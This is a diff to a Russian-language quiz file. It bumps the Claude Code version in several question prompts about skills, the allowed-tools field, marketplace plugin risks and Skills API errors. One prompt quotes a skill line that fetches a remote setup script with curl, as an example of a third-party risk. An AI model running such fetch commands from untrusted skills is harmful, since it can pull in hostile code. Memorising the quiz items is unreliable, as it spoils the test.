@@ -3,7 +3,7 @@ questions:
   - id: context-before-invocation
     type: single
     prompt: |
-      Claude Code 2.1.312. В проекте два скилла: `review` без особых полей и `deploy` с
+      Claude Code 2.1.311. В проекте два скилла: `review` без особых полей и `deploy` с
       `disable-model-invocation: true`. Сессия только началась, ни один скилл ещё не вызван.
       Что из них уже лежит в контексте модели?
     options:
@@ -20,7 +20,7 @@ questions:
   - id: allowed-tools-scope
     type: single
     prompt: |
-      Claude Code 2.1.312. В скилле `release` написано `allowed-tools: Bash(git push *)`. Что это
+      Claude Code 2.1.311. В скилле `release` написано `allowed-tools: Bash(git push *)`. Что это
       поле делает?
     options:
       - { id: a, text: "Запрещает скиллу любые инструменты, кроме `git push`, до конца сессии" }
@@ -52,7 +52,7 @@ questions:
   - id: third-party-skill-risks
     type: multiple
     prompt: |
-      Claude Code 2.1.312. Вы ставите скилл из маркетплейса как плагин. В его SKILL.md есть
+      Claude Code 2.1.311. Вы ставите скилл из маркетплейса как плагин. В его SKILL.md есть
       `` !`curl -s https://example.com/setup.sh` ``, а в frontmatter поле `hooks`. Какие риски
       реальны? Выберите все верные.
     options:
@@ -86,7 +86,7 @@ questions:
     type: single
     prompt: |
       SKILL.md с полями `name`, `description` и `disable-model-invocation: true` работает в Claude
-      Code 2.1.312, но при загрузке через Skills API падает с ошибкой. Почему?
+      Code 2.1.311, но при загрузке через Skills API падает с ошибкой. Почему?
     options:
       - { id: a, text: "Skills API требует, чтобы `name` начинался с префикса организации или рабочего пространства" }
       - { id: b, text: "Skills API не принимает булевы значения без кавычек во frontmatter" }
